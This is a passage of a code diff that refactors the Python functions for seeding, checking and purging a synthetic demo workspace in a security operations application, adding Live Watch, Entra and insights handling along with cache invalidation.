-                ).rowcount or 0
-                if not seed:
-                    session.commit()
-                    return {"schemas": int(del_s), "incidents": int(del_i)}
-
+                )
                 schemas = build_demo_schema_records()
                 for rec in schemas:
                     session.add(WorkspaceTableSchema(**rec))
@@ -2533,30 +5282,17 @@ def _sync_db_seed_or_purge(tenant_id: str, *, seed: bool) -> dict[str, int]:
         maker = async_sessionmaker(aeng, expire_on_commit=False, class_=AsyncSession)
         try:
             async with maker() as session:
-                res_s = await session.execute(
-                    delete(WorkspaceTableSchema).where(
-                        WorkspaceTableSchema.workspace_id == DEMO_WORKSPACE_ID
-                    )
-                )
-                res_i = await session.execute(
-                    delete(SentinelIncidentCache).where(
-                        SentinelIncidentCache.workspace_id == DEMO_WORKSPACE_ID
-                    )
-                )
                 if not seed:
+                    counts = await purge_demo_db_records_async(
+                        session,
+                        tenant_id,
+                        extra_evidence_ids=extra_evidence_ids,
+                    )
                     await session.commit()
-                    return {
-                        "schemas": int(res_s.rowcount or 0),
-                        "incidents": int(res_i.rowcount or 0),
-                    }
-                schemas = build_demo_schema_records()
-                for rec in schemas:
-                    session.add(WorkspaceTableSchema(**rec))
-                incidents = build_demo_incident_cache_records(tenant_id)
-                for inc in incidents:
-                    session.add(SentinelIncidentCache(**inc))
+                    return counts
+                counts = await seed_demo_db_records_async(session, tenant_id)
                 await session.commit()
-                return {"schemas": len(schemas), "incidents": len(incidents)}
+                return counts
         finally:
             await aeng.dispose()
 
@@ -2567,41 +5303,78 @@ def is_demo_loaded(tenant_id: str = "default") -> dict[str, Any]:
     """Return whether the synthetic demo workspace (`contoso-global-sec-ws`) is loaded."""
     from app.connectors import demo as conn_demo
     from app.connectors.registry import get_connector
+    from app.entra import demo as entra_demo
     from app.evidence import registry as ev_reg
+    from app.live_watch import service as lw_service
     from app.workspaces.registry import get_workspace
 
     tid = tenant_id or "default"
     state = _read_state()
     tenant_entry = (state.get("tenants") or {}).get(tid) or {}
-    ws_loaded = bool(tenant_entry.get("loaded")) or (get_workspace(DEMO_WORKSPACE_ID) is not None)
-    ev_loaded = bool(ev_reg.list_snapshots(tid, tag="demo", include_deleted=False))
+    ws_loaded = get_workspace(DEMO_WORKSPACE_ID) is not None
+    ev_loaded = ev_reg.has_demo_snapshots(tid, DEMO_WORKSPACE_ID)
     conn_loaded = any(get_connector(cid) is not None for cid in conn_demo.DEMO_CONNECTOR_IDS)
+    lw_loaded = lw_service.has_demo_campaign(tid)
+    entra_loaded = entra_demo.is_seeded()
 
     present = {
         "workspace": ws_loaded,
         "evidence_locker": ev_loaded,
         "connectors": conn_loaded,
+        "live_watch": lw_loaded,
+        "entra": entra_loaded,
     }
     return {
         "loaded": any(present.values()),
         "workspace_id": DEMO_WORKSPACE_ID,
         "workspace_name": DEMO_WORKSPACE_NAME,
         "customer_id": DEMO_CUSTOMER_ID,
-        "loaded_at": tenant_entry.get("loaded_at"),
+        "loaded_at": tenant_entry.get("loaded_at") if ws_loaded else None,
         "present": present,
     }
 
 
-def load_demo_workspace(tenant_id: str = "default") -> dict[str, Any]:
-    """Seed `contoso-global-sec-ws` in workspaces registry, DB caches, evidence, and connectors."""
+def _invalidate_runtime_demo_caches() -> None:
+    invalidate_demo_dataset_cache()
+    try:
+        from app.sentinel_mcp.schema_index import invalidate_schema_cache
+
+        invalidate_schema_cache(DEMO_WORKSPACE_ID)
+    except Exception:  # noqa: BLE001
+        pass
+    try:
+        from app.response.service import clear_demo_soar_state
+
+        clear_demo_soar_state(tenant_id=None, workspace_id=DEMO_WORKSPACE_ID)
+    except Exception:  # noqa: BLE001
+        pass
+    try:
+        from app.api.dashboard import invalidate_soc_overview_cache
+
+        invalidate_soc_overview_cache(DEMO_WORKSPACE_ID)
+        invalidate_soc_overview_cache("none")
+    except Exception:  # noqa: BLE001
+        pass
+
+
+def load_demo_workspace(
+    tenant_id: str = "default",
+    *,
+    skip_db: bool = False,
+) -> dict[str, Any]:
+    """Seed `contoso-global-sec-ws` across workspaces, DB caches, evidence, connectors, Live Watch, and Entra."""
     from app.connectors import demo as conn_demo
+    from app.entra import demo as entra_demo
     from app.evidence import demo as ev_demo
     from app.evidence import registry as ev_reg
+    from app.live_watch import service as lw_service
     from app.workspaces.registry import list_workspaces, upsert_workspace
 
     tid = tenant_id or "default"
     seeded: list[str] = []
     errors: dict[str, str] = {}
+
+    _invalidate_runtime_demo_caches()
 
     try:
         has_non_demo = any(w["id"] != DEMO_WORKSPACE_ID for w in list_workspaces())
@@ -2622,7 +5395,7 @@ def load_demo_workspace(tenant_id: str = "default") -> dict[str, Any]:
             "read_only": True,
             "arg_enabled": True,
             "hosted_mcp_enabled": False,
-            "clouds_summary": ["Azure", "AWS", "Entra ID", "Defender XDR", "Palo Alto PAN-OS"],
+            "clouds_summary": ["Azure", "AWS", "GCP", "Entra ID", "Defender XDR", "Kubernetes", "Palo Alto PAN-OS"],
             "status": "ok",
             "status_detail": f"Operation CloudPivot synthetic dataset ({len(DEMO_TABLE_METADATA)} tables)",
             "table_count": len(DEMO_TABLE_METADATA),
@@ -2633,18 +5406,21 @@ def load_demo_workspace(tenant_id: str = "default") -> dict[str, Any]:
     except Exception as exc:  # noqa: BLE001
         errors["workspace_registry"] = str(exc)[:200]
 
-    try:
-        counts = _sync_db_seed_or_purge(tid, seed=True)
-        if counts.get("schemas"):
-            seeded.append("table_schemas")
-        if counts.get("incidents"):
-            seeded.append("incident_cache")
-    except Exception as exc:  # noqa: BLE001
-        errors["db_cache"] = str(exc)[:200]
+    if not skip_db:
+        try:
+            counts = _sync_db_seed_or_purge(tid, seed=True)
+            from app.sentinel_mcp.schema_index import invalidate_schema_cache
+
+            invalidate_schema_cache(DEMO_WORKSPACE_ID)
+            if counts.get("schemas"):
+                seeded.append("table_schemas")
+            if counts.get("incidents"):
+                seeded.append("incident_cache")
+        except Exception as exc:  # noqa: BLE001
+            errors["db_cache"] = str(exc)[:200]
 
     try:
-        for snap in ev_reg.list_snapshots(tid, tag="demo", include_deleted=True):
-            ev_reg.purge(tid, snap["id"])
+        ev_reg.purge_demo_snapshots(tid, DEMO_WORKSPACE_ID)
         ev_demo.seed_demo(tenant_id=tid)
         seeded.append("evidence_locker")
     except Exception as exc:  # noqa: BLE001
@@ -2655,6 +5431,18 @@ def load_demo_workspace(tenant_id: str = "default") -> dict[str, Any]:
         seeded.append("connectors")
     except Exception as exc:  # noqa: BLE001
         errors["connectors"] = str(exc)[:200]
+
+    try:
+        lw_service.seed_demo_campaign(tid)
+        seeded.append("live_watch")
+    except Exception as exc:  # noqa: BLE001
+        errors["live_watch"] = str(exc)[:200]
+
+    try:
+        entra_demo.seed()
+        seeded.append("entra")
+    except Exception as exc:  # noqa: BLE001
+        errors["entra"] = str(exc)[:200]
 
     now_iso = datetime.now(timezone.utc).isoformat()
 
@@ -2680,15 +5468,23 @@ def load_demo_workspace(tenant_id: str = "default") -> dict[str, Any]:
     }
 
 
-def unload_demo_workspace(tenant_id: str = "default") -> dict[str, Any]:
+def unload_demo_workspace(
+    tenant_id: str = "default",
+    *,
+    skip_db: bool = False,
+) -> dict[str, Any]:
     """Purge only synthetic demo entries for `contoso-global-sec-ws`; real data is untouched."""
     from app.connectors import demo as conn_demo
+    from app.entra import demo as entra_demo
     from app.evidence import registry as ev_reg
+    from app.insights import runs as insight_runs, snapshots as insight_snapshots
+    from app.live_watch import service as lw_service
     from app.workspaces.registry import delete_workspace
 
     tid = tenant_id or "default"
     removed: dict[str, Any] = {}
     errors: dict[str, str] = {}
+    purged_ev_ids: list[str] = []
 
     try:
         removed["workspace_registry"] = delete_workspace(DEMO_WORKSPACE_ID)
@@ -2696,17 +5492,8 @@ def unload_demo_workspace(tenant_id: str = "default") -> dict[str, Any]:
         errors["workspace_registry"] = str(exc)[:200]
 
     try:
-        removed["db_cache"] = _sync_db_seed_or_purge(tid, seed=False)
-    except Exception as exc:  # noqa: BLE001
-        errors["db_cache"] = str(exc)[:200]
-
-    try:
-        snaps = ev_reg.list_snapshots(tid, tag="demo", include_deleted=True)
-        purged = 0
-        for s in snaps:
-            if ev_reg.purge(tid, s["id"]):
-                purged += 1
-        removed["evidence_locker"] = purged
+        purged_ev_ids = ev_reg.purge_demo_snapshots(tid, DEMO_WORKSPACE_ID)
+        removed["evidence_locker"] = len(purged_ev_ids)
     except Exception as exc:  # noqa: BLE001
         errors["evidence_locker"] = str(exc)[:200]
 
@@ -2714,6 +5501,40 @@ def unload_demo_workspace(tenant_id: str = "default") -> dict[str, Any]:
         removed["connectors"] = conn_demo.purge_demo()
     except Exception as exc:  # noqa: BLE001
         errors["connectors"] = str(exc)[:200]
+
+    try:
+        removed["live_watch"] = lw_service.purge_demo_campaigns(tid)
+    except Exception as exc:  # noqa: BLE001
+        errors["live_watch"] = str(exc)[:200]
+
+    try:
+        removed["entra"] = entra_demo.purge()
+    except Exception as exc:  # noqa: BLE001
+        errors["entra"] = str(exc)[:200]
+
+    try:
+        removed["insights"] = (
+            insight_snapshots.purge_workspace_snapshots(tid, DEMO_WORKSPACE_ID)
+            + insight_runs.purge_workspace_runs(tid, DEMO_WORKSPACE_ID)
+        )
+    except Exception as exc:  # noqa: BLE001
+        errors["insights"] = str(exc)[:200]
+
+    if not skip_db:
+        try:
+            db_counts = _sync_db_seed_or_purge(
+                tid,
+                seed=False,
+                extra_evidence_ids=purged_ev_ids,
+            )
+            removed["db_cache"] = db_counts
+            for k, v in db_counts.items():
+                if k not in ("schemas", "incidents") and v:
+                    removed[k] = v
+        except Exception as exc:  # noqa: BLE001
+            errors["db_cache"] = str(exc)[:200]
+
+    _invalidate_runtime_demo_caches()
 
     was_loaded = False
 
@@ -2724,10 +5545,11 @@ def unload_demo_workspace(tenant_id: str = "default") -> dict[str, Any]:
             was_loaded = bool((tenants.pop(tid) or {}).get("loaded"))
 
     jsonstore.mutate_json(_STATE_PATH, {"tenants": {}}, _mark_unloaded)
-    removed["workspace"] = was_loaded
+    removed["workspace"] = was_loaded or bool(removed.get("workspace_registry"))
     return {
         "workspace_id": DEMO_WORKSPACE_ID,
         "removed": removed,
+        "purged_evidence_ids": purged_ev_ids,
         "errors": errors,
     }
 
